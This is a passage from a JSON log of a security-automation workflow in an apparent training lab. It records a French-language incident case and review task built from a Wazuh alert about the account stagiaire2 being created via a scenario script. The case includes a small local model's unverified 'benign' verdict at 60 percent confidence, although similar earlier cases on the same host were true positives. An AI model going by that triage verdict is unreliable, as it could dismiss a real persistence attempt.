+      "close_time": "2026-12-28T19:23:33.121232Z",
+      "action_result": {
+        "data": {
+          "_createdAt": 1798485812026,
+          "_createdBy": "workflows@soar.labo",
+          "_id": "~20672",
+          "_type": "Case",
+          "access": {
+            "_kind": "OrganisationAccessKind"
+          },
+          "assignee": "workflows@soar.labo",
+          "customFields": [],
+          "description": "**Alerte Wazuh** 1798485750.372142, règle 5902, 2026-12-28T19:22:30.768+0000\n\n## Avis généré par IA, à vérifier\n\nVerdict : **benin**, confiance annoncée 60 sur 100.\n\nUn compte stagiaire2 a été créé à 19:22:30. Avant cette création, un sudo vers ROOT a été effectué à la même heure, ainsi qu'une ajout d'un groupe. Le compte a immédiatement été configuré avec un mot de passe. Aucune activité malveillante n'a été observée après la création, ni tentative d'accès ou lecture de /etc/shadow. Les actions sont cohérentes avec une configuration d'utilisateur standard, mais la présence d'un sudo vers ROOT soulève une légère inquiétude sur le contexte d'usage du compte. Ce n'est pas une preuve directe de malveillance, mais un élément suspect à surveiller.\n\nModèle local qwen3:4b-instruct. Il peut se tromper : compare avec les alertes ci-dessous.\n\n## Alertes de la machine, 3 dernières minutes\n\n| Heure UTC | Règle | Description | Détail |\n| --- | --- | --- | --- |\n| 19:22:30 | 5402 | Successful sudo to ROOT executed. | /usr/bin/bash scenarios/s3-compte.sh |\n| 19:22:30 | 5901 | New group added to the system. |  |\n| 19:22:30 | 5902 | New user added to the system. | stagiaire2 |\n| 19:22:30 | 5555 | PAM: User changed password. | stagiaire2 |\n\n## Derniers dossiers de cette machine\n\nn° 10 Compte support2 créé sur victime, TruePositive\nn° 9 Compte support2 créé sur victime, New\nn° 8 Fichier malveillant sur victime, New\n",
+          "extraData": {},
+          "flag": false,
+          "newDate": 1798485811974,
+          "number": 11,
+          "pap": 2,
+          "papLabel": "AMBER",
+          "severity": 2,
+          "severityLabel": "MEDIUM",
+          "stage": "New",
+          "startDate": 1798485811974,
+          "status": "New",
+          "tags": [
+            "T1136.001",
+            "agent:001",
+            "avis-ia:benin",
+            "compte-cree"
+          ],
+          "timeToDetect": 0,
+          "title": "Compte stagiaire2 créé sur victime",
+          "tlp": 2,
+          "tlpLabel": "AMBER",
+          "userPermissions": [
+            "manageCase/create",
+            "manageOrchestrator/readWorkflows",
+            "manageAlert/update",
+            "manageOrchestrator/deleteWorkflows",
+            "manageOrchestrator/deleteVariables",
+            "manageProcedure",
+            "managePage",
+            "manageObservable",
+            "manageCase/delete",
+            "manageCaseReport",
+            "manageAlert/delete",
+            "accessTheHiveFS",
+            "manageDashboard",
+            "manageKnowledgeBase",
+            "manageAction",
+            "manageOrchestrator/writeWorkflows",
+            "manageShare",
+            "manageAnalyse",
+            "manageFunction/invoke",
+            "manageTask",
+            "manageCase/merge",
+            "manageOrchestrator/readVariables",
+            "manageCustomEvent",
+            "manageAlert/import",
+            "manageCase/changeOwnership",
+            "manageComment",
+            "manageAlert/reopen",
+            "manageOrchestrator/writeVariables",
+            "manageAlert/create",
+            "manageCase/update",
+            "manageCase/reopen"
+          ]
+        },
+        "headers": {
+          "content-length": "2750",
+          "content-type": "application/json",
+          "date": "Mon, 28 Dec 2026 19:23:32 GMT",
+          "permissions-policy": "camera=(), microphone=(), geolocation=()",
+          "referrer-policy": "strict-origin-when-cross-origin",
+          "request-id": "d58f64a88918a203:-35601e26:1a2bdb08f83:-8000:1241",
+          "trace-id": "2ea787cb9c10fc22",
+          "x-content-type-options": "nosniff",
+          "x-frame-options": "DENY",
+          "x-permitted-cross-domain-policies": "none"
+        },
+        "status_code": 201
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "a_relire",
+      "action_name": "core.http_request",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:23:33.174724Z",
+      "close_time": "2026-12-28T19:23:35.154602Z",
+      "action_result": {
+        "data": {
+          "_createdAt": 1798485814030,
+          "_createdBy": "workflows@soar.labo",
+          "_id": "~8208",
+          "_type": "Task",
+          "description": "Aucune action n'est proposée. Vérifie que la création du compte est légitime, puis clos le dossier.",
+          "extraData": {},
+          "flag": false,
+          "group": "Revue",
+          "mandatory": true,
+          "order": 1,
+          "status": "Waiting",
+          "title": "Relire le dossier"
+        },
+        "headers": {
+          "content-length": "330",
+          "content-type": "application/json",
+          "date": "Mon, 28 Dec 2026 19:23:34 GMT",
+          "permissions-policy": "camera=(), microphone=(), geolocation=()",
+          "referrer-policy": "strict-origin-when-cross-origin",
+          "request-id": "d58f64a88918a203:-35601e26:1a2bdb08f83:-8000:1242",
+          "trace-id": "07fbb85a1532135b",
+          "x-content-type-options": "nosniff",
+          "x-frame-options": "DENY",
+          "x-permitted-cross-domain-policies": "none"
+        },
+        "status_code": 201
+      },
+      "action_error": null
+    },
+    {
+      "action_ref": "__workflow_completed__",
+      "action_name": "__workflow_completed__",
+      "status": "COMPLETED",
+      "start_time": "2026-12-28T19:23:35.168941Z",
+      "close_time": "2026-12-28T19:23:35.168941Z",
+      "action_result": {
+        "environment": "default",
+        "logical_time": "2026-12-28T19:22:31.849031+00:00",
+        "trigger_chain": [],
+        "tunnel": null,
+        "wf_exec_id": "wf_7Fq0cmMCY4EJbEh5DfuKpm/exec_7sqaYd3mpYGXnpE3j28w1e",
+        "wf_id": "fbf2bb90-c206-4b37-a6e8-40e3987ce0bc",
+        "wf_run_id": "01a2be1a-b82f-4a7a-af71-b19b91344b8b"
+      },
+      "action_error": null
+    }
+  ]
+}
